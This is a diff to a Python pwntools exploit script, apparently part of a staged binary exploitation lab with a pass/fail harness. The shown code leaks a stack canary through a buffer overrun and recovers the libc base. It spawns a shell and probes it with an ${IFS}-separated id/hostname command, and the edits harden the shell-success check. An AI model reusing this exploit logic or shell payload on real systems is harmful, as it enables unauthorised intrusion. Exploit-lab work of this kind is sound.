@@ -55,7 +55,7 @@ def _send_chunk(mfd, data):
 
 def attempt(libc):
     m, s = pty.openpty()
-    set_tty(s)
+    set_tty_canonical(s)   # ^D を EOF として使う（raw だと read が 0 を返さない）
     p = subprocess.Popen(argv(BIN), stdin=s, stdout=s, stderr=s, close_fds=True)
 
     # 1) カナリア leak: buf[264]=LSB を 'B' で上書き、後続 7 バイト(canary[1..7])を漏らす
@@ -98,12 +98,13 @@ def attempt(libc):
     time.sleep(0.3)
 
     # 4) 対話シェル
-    os.write(m, f"id; hostname; echo {stage_marker(6)}\n".encode())
+    # ${IFS} で送る（題材の echo では "MARKER${IFS}OK" のままなので偽陽性にならない）
+    os.write(m, f"id;hostname;echo${{IFS}}{stage_marker(6)}${{IFS}}OK\n".encode())
     time.sleep(0.4)
     out = read_for(m, 2.0)
     p.kill(); os.close(m); os.close(s)
 
-    if stage_marker(6).encode() in out or b"uid=" in out:
+    if f"{stage_marker(6)} OK".encode() in out or b"uid=" in out:
         return (libc.address, canary, out), None
     return None, "no shell"
 
@@ -120,7 +121,7 @@ def main():
             log.success("libc base     = %#x", base)
             log.success("書式文字列バグ無し・read() の非 NUL 終端だけでデフォルト防御フルを破ったシェル(try %d):\n%s",
                         i, out.decode(errors="replace").strip())
-            return
+            return True
         log.info("try %d: %s", i, err)
     # pwntools の log.error は例外を投げる（トレースバックで落ちる）ので failure を使う
     log.failure("40 回試してシェルに届かなかった")
@@ -130,16 +131,7 @@ def main():
 def run() -> bool:
     """段階を実行して成否だけを返す（CLI が RESULT 行を出す）。
 
-    旧スクリプトの `main()` は「成功なら return 0 / 失敗なら return 1」のもの、
-    何も返さず print で終わるもの、`sys.exit(0/1)` で終わるものが混在しているので、
-    3つとも同じ意味に畳む（None は成功、SystemExit はそのコード）。
+    以前は main() が成功時に None を返し、run() の「None は成功」で畳んでいたため、
+    **シェルを取れていなくても PASS** していた。いまは main() が bool を返す。
     """
-    try:
-        rc = main()
-    except SystemExit as e:
-        rc = e.code if isinstance(e.code, int) else (0 if e.code is None else 1)
-    if rc is None:            # print だけで終わる段階は成功扱い
-        return True
-    if isinstance(rc, bool):  # True/False を返す段階（mprotect）
-        return rc
-    return rc == 0            # 0/1 を返す段階
+    return bool(main())
